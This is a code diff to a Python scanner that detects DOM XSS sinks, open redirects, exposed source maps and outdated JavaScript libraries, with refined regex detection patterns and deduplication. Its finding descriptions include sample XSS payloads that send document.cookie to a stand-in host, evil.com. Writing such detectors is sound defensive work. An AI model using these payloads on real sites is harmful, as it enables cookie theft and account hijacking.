@@ -16,6 +16,7 @@ from .base import BaseScanner
 from ..models import Finding, ScanResult, Severity
 
 _JS_EXTENSIONS = (".js", ".mjs", ".cjs", ".jsx", ".ts", ".tsx", ".vue", ".svelte")
+_LIB_KEYWORDS = ("jquery", "angular", "lodash", "moment", "bootstrap")
 
 # ---------------------------------------------------------------------------
 # DOM XSS sinks
@@ -25,7 +26,7 @@ _XSS_SINKS: List[Tuple[str, re.Pattern, Severity, str, str, str]] = [
     # (title, pattern, severity, description, exploit, cwe)
     (
         "innerHTML assignment",
-        re.compile(r"""\.innerHTML\s*[+]?=\s*(?!["'`][^"'`]*["'`]\s*;?$)"""),
+        re.compile(r"""\.innerHTML\s*(?:\+=|=(?!=))(?!\s*["'`][^"'`]*["'`]\s*(?:[;,\n\r)]|$))"""),
         Severity.HIGH,
         "Direct innerHTML assignment with dynamic data enables DOM-based XSS.",
         "Attacker crafts URL with payload: ?param=<img src=x onerror=fetch('https://evil.com/steal?c='+document.cookie)> — if the parameter reaches innerHTML, arbitrary JS executes in the victim's browser, stealing cookies, keylogging, or injecting phishing forms.",
@@ -33,7 +34,7 @@ _XSS_SINKS: List[Tuple[str, re.Pattern, Severity, str, str, str]] = [
     ),
     (
         "outerHTML assignment",
-        re.compile(r"""\.outerHTML\s*[+]?="""),
+        re.compile(r"""\.outerHTML\s*(?:\+=|=(?!=))"""),
         Severity.HIGH,
         "outerHTML assignment with user input enables DOM-based XSS.",
         "Same as innerHTML — attacker injects HTML that replaces DOM elements. Can inject script tags or event handlers to execute arbitrary code.",
@@ -110,7 +111,7 @@ _DANGEROUS_PATTERNS: List[Tuple[str, re.Pattern, Severity, str, str, str]] = [
     ),
     (
         "location.href assignment from input",
-        re.compile(r"""(?:(?:window\.)?location(?:\.href)?\s*=\s*(?!['"])|(?:location\.replace|location\.assign|window\.open)\s*\(\s*(?!['"]))"""),
+        re.compile(r"""(?:(?:window\.)?location(?:\.href)?\s*=(?!=)(?!\s*["'`][^"'`]*["'`]\s*(?:[;,\n\r)]|$))|(?:location\.replace|location\.assign|window\.open)\s*\((?!\s*["'`][^"'`]*["'`]\s*\)))"""),
         Severity.MEDIUM,
         "Dynamic URL redirect — potential open redirect or javascript: URI injection.",
         "Attacker crafts: ?redirect=javascript:fetch('https://evil.com/steal?c='+document.cookie). If the parameter reaches location.href, the JS executes. Even without javascript:, open redirects enable phishing: victim sees trusted domain, gets sent to evil.com login page.",
@@ -141,35 +142,35 @@ _DANGEROUS_PATTERNS: List[Tuple[str, re.Pattern, Severity, str, str, str]] = [
 _LIB_PATTERNS: List[Tuple[str, re.Pattern, str, str, str]] = [
     (
         "jQuery",
-        re.compile(r"""jquery[./\s-]v?(\d+\.\d+(?:\.\d+)?)""", re.IGNORECASE),
+        re.compile(r"""(?:jquery(?:[.\-_/@ ]+v?|\s+javascript\s+library\s+v?)|jquery(?:\.min)?\.js\?(?:ver|v)=)(\d+\.\d+(?:\.\d+)?)""", re.IGNORECASE),
         "3.5.0",
         "jQuery < 3.5.0 has XSS vulnerabilities (CVE-2020-11022, CVE-2020-11023) in .html() and .append() methods.",
         "CWE-79",
     ),
     (
         "Angular.js",
-        re.compile(r"""angular(?:\.min)?\.js.*?(\d+\.\d+\.\d+)""", re.IGNORECASE),
+        re.compile(r"""(?:angular(?:js)?[.\-_/@ ]+v?|angular(?:\.min)?\.js\?(?:ver|v)=)(\d+\.\d+\.\d+)""", re.IGNORECASE),
         "1.6.0",
         "AngularJS < 1.6 has sandbox escape vulnerabilities allowing template injection → XSS.",
         "CWE-79",
     ),
     (
         "Lodash",
-        re.compile(r"""lodash(?:\.min)?\.js.*?(\d+\.\d+\.\d+)""", re.IGNORECASE),
+        re.compile(r"""(?:lodash[.\-_/@ ]+v?|lodash(?:\.min)?\.js\?(?:ver|v)=)(\d+\.\d+\.\d+)""", re.IGNORECASE),
         "4.17.21",
         "Lodash < 4.17.21 has prototype pollution (CVE-2021-23337) enabling RCE in some contexts.",
         "CWE-1321",
     ),
     (
         "Moment.js",
-        re.compile(r"""moment(?:\.min)?\.js.*?(\d+\.\d+\.\d+)""", re.IGNORECASE),
+        re.compile(r"""(?:moment[.\-_/@ ]+v?|moment(?:\.min)?\.js\?(?:ver|v)=)(\d+\.\d+\.\d+)""", re.IGNORECASE),
         "2.29.4",
         "Moment.js < 2.29.4 has ReDoS vulnerability (CVE-2022-31129) and is deprecated.",
         "CWE-1333",
     ),
     (
         "Bootstrap",
-        re.compile(r"""bootstrap(?:\.min)?\.(?:js|css).*?v?(\d+\.\d+\.\d+)""", re.IGNORECASE),
+        re.compile(r"""(?:bootstrap(?!-icons)[.\-_/@ ]+v?|bootstrap(?:\.min)?\.(?:js|css)\?(?:ver|v)=)(\d+\.\d+\.\d+)""", re.IGNORECASE),
         "5.2.0",
         "Bootstrap < 5.2 has XSS vulnerabilities in tooltip and popover components.",
         "CWE-79",
@@ -207,24 +208,33 @@ class JavaScriptScanner(BaseScanner):
 
     def scan(self) -> ScanResult:
         start = time.time()
-        js_files = self._get_downloaded_files(extensions=_JS_EXTENSIONS)
-        self._log(f"Scanning {len(js_files)} JavaScript files...")
+        all_files = (
+            getattr(self._report, "files", None)
+            or getattr(self._report, "downloaded_files", None)
+            or []
+        ) if self._report else []
 
-        for f in js_files:
-            self._scan_file(f.local_path, f.url)
-
-        # Scan inline scripts and event handlers from HTML files
+        js_files = []
         html_files = []
-        all_files = getattr(self._report, "files", None) or getattr(self._report, "downloaded_files", None) or []
+        seen_js_paths = set()
         for f in all_files:
             if getattr(f, "error", "") or not getattr(f, "local_path", ""):
                 continue
             lower = f.local_path.lower()
-            ct = getattr(f, "content_type", "").lower()
-            if any(lower.endswith(ext) for ext in (".html", ".htm", ".php", ".asp", ".aspx", ".jsp")) or "text/html" in ct or "." not in os.path.basename(f.local_path):
+            ct = (getattr(f, "content_type", "") or "").lower()
+            if any(lower.endswith(ext) for ext in _JS_EXTENSIONS) or "javascript" in ct or "ecmascript" in ct:
+                js_files.append(f)
+                seen_js_paths.add(f.local_path)
+            elif any(lower.endswith(ext) for ext in (".html", ".htm", ".php", ".asp", ".aspx", ".jsp")) or "text/html" in ct:
                 html_files.append(f)
 
-        self._scan_html_inline_scripts(html_files)
+        self._log(f"Scanning {len(js_files)} JavaScript files...")
+        seen_libs: set = set()
+
+        for f in js_files:
+            self._scan_file(f.local_path, f.url, seen_libs)
+
+        self._scan_html_inline_scripts(html_files, seen_libs)
 
         # Check for source maps
         self._check_source_maps()
@@ -232,8 +242,10 @@ class JavaScriptScanner(BaseScanner):
         self._log(f"JS scan complete: {len(self._findings)} findings")
         return self._build_result(start, files_scanned=len(js_files) + len(html_files))
 
-    def _scan_html_inline_scripts(self, html_files: list) -> None:
-        """Extract and scan inline <script> blocks and on* event handler attributes from HTML files."""
+    def _scan_html_inline_scripts(self, html_files: list, seen_libs: Optional[set] = None) -> None:
+        """Extract and scan inline <script> blocks, on* handlers, and library refs from HTML files."""
+        if seen_libs is None:
+            seen_libs = set()
         for hf in html_files:
             try:
                 if not os.path.isfile(hf.local_path):
@@ -246,6 +258,12 @@ class JavaScriptScanner(BaseScanner):
 
                 from bs4 import BeautifulSoup
                 soup = BeautifulSoup(content, "html.parser")
+
+                # Scan <script src=...> and <link href=...> for outdated libraries
+                for tag in soup.find_all(["script", "link"]):
+                    ref = tag.get("src") or tag.get("href")
+                    if isinstance(ref, str) and ref.strip():
+                        self._check_libraries(ref.strip(), hf.local_path, hf.url, ln=0, seen_libs=seen_libs)
 
                 # Scan inline <script> tags
                 script_idx = 0
@@ -264,6 +282,8 @@ class JavaScriptScanner(BaseScanner):
                     for line_num, line in enumerate(script_body.splitlines(), 1):
                         self._check_xss_sinks(line, virtual_fp, virtual_url, line_num)
                         self._check_dangerous(line, virtual_fp, virtual_url, line_num)
+                        if line_num <= 20 or len(line) > 500 or any(kw in line.lower() for kw in _LIB_KEYWORDS):
+                            self._check_libraries(line, virtual_fp, virtual_url, ln=line_num, seen_libs=seen_libs)
 
                 # Scan inline on* event handler attributes
                 for tag in soup.find_all(True):
@@ -276,30 +296,48 @@ class JavaScriptScanner(BaseScanner):
             except Exception as e:
                 self._log(f"Error scanning inline scripts in {hf.url}: {e}")
 
-    def _scan_file(self, filepath: str, url: str) -> None:
+    def _scan_file(self, filepath: str, url: str, seen_libs: Optional[set] = None) -> None:
+        if seen_libs is None:
+            seen_libs = set()
         try:
+            if not os.path.isfile(filepath):
+                return
             size = os.path.getsize(filepath)
             if size > 2_000_000:
                 return
+
+            if url:
+                self._check_libraries(url, filepath, url, ln=0, seen_libs=seen_libs)
 
             with open(filepath, "r", encoding="utf-8", errors="ignore") as f:
                 for line_num, line in enumerate(f, 1):
                     self._check_xss_sinks(line, filepath, url, line_num)
                     self._check_dangerous(line, filepath, url, line_num)
-                    if line_num <= 20:
-                        self._check_libraries(line, filepath, url)
+                    if line_num <= 20 or len(line) > 500 or any(kw in line.lower() for kw in _LIB_KEYWORDS):
+                        self._check_libraries(line, filepath, url, ln=line_num, seen_libs=seen_libs)
         except (OSError, IOError):
             pass
 
+    @staticmethod
+    def _extract_snippet(line: str, start: int, end: int) -> str:
+        """Return a local snippet around a match, especially for minified single-line bundles."""
+        if len(line) <= 200:
+            return line.strip()[:200]
+        ctx_start = max(0, start - 60)
+        ctx_end = min(len(line), end + 100)
+        return line[ctx_start:ctx_end].strip()[:200]
+
     def _check_xss_sinks(self, line: str, fp: str, url: str, ln: int) -> None:
         for title, pattern, severity, desc, exploit, cwe in _XSS_SINKS:
-            if pattern.search(line):
+            for idx, m in enumerate(pattern.finditer(line)):
+                if idx >= 20:
+                    break
                 self._add_finding(Finding(
                     severity=severity,
                     category="javascript",
                     title=title,
                     description=desc,
-                    evidence=line.strip()[:200],
+                    evidence=self._extract_snippet(line, m.start(), m.end()),
                     file_path=fp,
                     line_number=ln,
                     url=url,
@@ -315,13 +353,15 @@ class JavaScriptScanner(BaseScanner):
 
     def _check_dangerous(self, line: str, fp: str, url: str, ln: int) -> None:
         for title, pattern, severity, desc, exploit, cwe in _DANGEROUS_PATTERNS:
-            if pattern.search(line):
+            for idx, m in enumerate(pattern.finditer(line)):
+                if idx >= 20:
+                    break
                 self._add_finding(Finding(
                     severity=severity,
                     category="javascript",
                     title=title,
                     description=desc,
-                    evidence=line.strip()[:200],
+                    evidence=self._extract_snippet(line, m.start(), m.end()),
                     file_path=fp,
                     line_number=ln,
                     url=url,
@@ -335,11 +375,18 @@ class JavaScriptScanner(BaseScanner):
                     },
                 ))
 
-    def _check_libraries(self, line: str, filepath: str, url: str) -> None:
+    def _check_libraries(
+        self, line: str, filepath: str, url: str, ln: int = 0, seen_libs: Optional[set] = None,
+    ) -> None:
         for lib_name, pattern, safe_ver, desc, cwe in _LIB_PATTERNS:
             m = pattern.search(line)
             if m:
                 version = m.group(1)
+                dedup_key = (lib_name, version, url)
+                if seen_libs is not None:
+                    if dedup_key in seen_libs:
+                        continue
+                    seen_libs.add(dedup_key)
                 if _version_lt(version, safe_ver):
                     self._add_finding(Finding(
                         severity=Severity.MEDIUM,
@@ -348,11 +395,12 @@ class JavaScriptScanner(BaseScanner):
                         description=desc,
                         evidence=f"{lib_name} version {version} detected (safe: >= {safe_ver})",
                         file_path=filepath,
+                        line_number=ln,
                         url=url,
                         remediation=f"Update {lib_name} to version {safe_ver} or later. Check the changelog for breaking changes.",
                         metadata={
                             "exploit": f"Known CVEs exist for {lib_name} < {safe_ver}. Attackers use automated scanners to detect outdated libraries and apply known exploits. Public exploit code is typically available on GitHub.",
-                            "impact": f"Depends on the specific CVE — typically XSS, prototype pollution, or ReDoS",
+                            "impact": "Depends on the specific CVE — typically XSS, prototype pollution, or ReDoS",
                             "cwe": cwe,
                             "owasp": "A06:2021 Vulnerable and Outdated Components",
                             "time_to_exploit": "~5 minutes with known exploit",
@@ -362,12 +410,18 @@ class JavaScriptScanner(BaseScanner):
     def _check_source_maps(self) -> None:
         map_files = self._get_downloaded_files(extensions=(".map",))
         for f in map_files:
+            if not f.local_path or not os.path.isfile(f.local_path):
+                continue
+            try:
+                map_size = os.path.getsize(f.local_path)
+            except OSError:
+                continue
             self._add_finding(Finding(
                 severity=Severity.MEDIUM,
                 category="javascript",
                 title="Source map file exposed",
                 description="Source map exposes the original, unminified source code including comments, variable names, and file structure.",
-                evidence=f"Source map: {os.path.basename(f.local_path)} ({os.path.getsize(f.local_path)} bytes)",
+                evidence=f"Source map: {os.path.basename(f.local_path)} ({map_size} bytes)",
                 file_path=f.local_path,
                 url=f.url,
                 remediation="Remove .map files from production servers. Configure build tools to not generate source maps for production, or restrict access via server configuration.",
